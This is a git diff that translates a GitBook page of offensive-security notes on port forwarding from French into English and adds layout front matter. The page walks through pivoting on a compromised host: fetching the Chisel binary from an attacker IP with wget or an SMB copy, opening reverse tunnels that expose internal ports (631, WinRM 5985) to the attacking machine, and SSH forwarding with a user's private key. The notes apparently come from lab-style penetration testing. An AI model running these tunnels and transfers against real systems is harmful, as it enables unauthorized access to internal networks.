@@ -1,11 +1,33 @@
 ---
+description: >-
+  Offensive security notes for Port Forwarding Techniques, with
+  practical commands, exploitation workflow, validation steps, and pentesting
+  context.
 icon: folder-tree
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Techniques de redirection de ports
+# Port Forwarding Techniques
 
 {% hint style="info" %}
-**Port forwarding** (redirection de port) est une technique réseau qui permet de rediriger les connexions d’un port spécifique d’une machine vers une autre machine ou un autre port. Cela est souvent utilisé pour accéder à des services internes depuis l'extérieur, en traversant des pare-feux ou des routeurs.
+**Port forwarding** is a network technique that redirects connections from a specific port on one machine to another machine or port. This is often used to access internal services from the outside, passing through firewalls or routers.
 {% endhint %}
 
 <pre class="language-bash"><code class="lang-bash">netstat -tuln
@@ -16,7 +38,7 @@ icon: folder-tree
 
 ### Linux
 
-Nous avons d'abord compilé Chisel sur notre machine locale :
+We first compiled Chisel on our local machine:
 
 {% embed url="https://github.com/jpillora/chisel" %}
 
@@ -29,7 +51,7 @@ go build -ldflags "-s -w" .
 upx chisel
 ```
 
-Ensuite, nous avons transféré l'exécutable Chisel vers la machine victime via un serveur HTTP Python3
+Then transfer the Chisel executable to the victim machine through a Python3 HTTP server:
 
 ```bash
 python3 -m http.server 8080
@@ -38,12 +60,12 @@ wget http://10.10.14.4:8080/chisel
 
 <figure><img src="../.gitbook/assets/image (1031).png" alt=""><figcaption></figcaption></figure>
 
-Sur notre machine, nous avons démarré le serveur Chisel :
+On our machine, we started the Chisel server:
 
 <pre class="language-bash"><code class="lang-bash"><strong>./chisel server -p 8888 -reverse
 </strong></code></pre>
 
-Puis, sur la machine victime, nous avons configuré le client Chisel pour rediriger le port 631 vers notre machine locale :
+On the victim machine, configure the Chisel client to forward port 631 back to the attacking machine:
 
 ```bash
 ./chisel client 10.10.14.4:8888 R:631:127.0.0.1:631
@@ -55,8 +77,8 @@ Puis, sur la machine victime, nous avons configuré le client Chisel pour rediri
 
 {% embed url="https://github.com/jpillora/chisel/releases" %}
 
-**Téléchargement et préparation des fichiers :**\
-Nous avons téléchargé les fichiers **Chisel** compressés, à savoir :
+**Downloading and preparing files:**\
+We downloaded the compressed **Chisel** files, namely:
 
 * `chisel-linux`
 * `chisel-windows.exe`
@@ -65,7 +87,7 @@ Nous avons téléchargé les fichiers **Chisel** compressés, à savoir :
 
 {% embed url="https://github.com/jpillora/chisel/releases/download/v1.10.1/chisel_1.10.1_windows_amd64.gz" %}
 
-Après les avoir extraits, nous avons transféré le fichier **Chisel** pour Windows vers la machine cible :
+After extracting the files, transfer the **Chisel** binary to the Windows target:
 
 ```bash
 copy \\10.10.14.3\smb\chisel-windows.exe chisel-windows.exe
@@ -73,14 +95,14 @@ copy \\10.10.14.3\smb\chisel-windows.exe chisel-windows.exe
 
 <figure><img src="../.gitbook/assets/image (2493).png" alt=""><figcaption></figcaption></figure>
 
-**Mise en écoute sur la machine attaquante avec Chisel :**\
-Nous avons lancé **Chisel** en mode serveur sur la machine attaquante sur le port 8888 :
+**Listening on the attacking machine with Chisel:**\
+Launch **Chisel** in server mode on the attacking machine on port 8888:
 
 ```bash
 ./chisel-linux server -p 8888 -reverse
 ```
 
-Ensuite, sur la machine Windows cible, nous avons exécuté **Chisel** en mode client pour nous connecter à notre machine attaquante et rediriger le port 5985 vers notre machine :
+Then, on the Windows machine, execute **Chisel** in client mode and forward port 5985 back to the attacking machine:
 
 ```bash
 chisel-windows.exe client 10.10.14.3:8888 R:5985:127.0.0.1:5985
@@ -90,7 +112,7 @@ chisel-windows.exe client 10.10.14.3:8888 R:5985:127.0.0.1:5985
 
 ## SSH :
 
-Nous redirigeons les ports internes vers notre machine d'attaque en utilisant la clé privée de l'utilisateur et en appliquant les bonnes permissions :
+We redirect the internal ports to our machine and use the private user key and apply the good permissions:
 
 ```bash
 chmod 600 id_rsa
